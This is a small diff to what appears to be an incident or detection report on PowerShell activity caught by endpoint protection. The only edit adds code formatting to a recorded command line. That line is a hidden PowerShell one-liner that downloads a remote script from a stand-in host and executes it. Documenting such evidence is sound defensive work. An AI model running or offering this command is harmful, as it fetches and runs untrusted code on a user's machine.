@@ -24,7 +24,7 @@ engineering technique.
 
 PowerShell activity was detected by endpoint protection.
 
-**Command line:** powershell -w h -nop -c "iex (iwr https://edge-static-cdn.example/v.txt -UseBasicParsing)"
+**Command line:** ```powershell -w h -nop -c "iex (iwr https://edge-static-cdn.example/v.txt -UseBasicParsing)"```
 **Parent process:** explorer.exe
 **Timestamp:** 2026-12-27 09:08:32 UTC
 
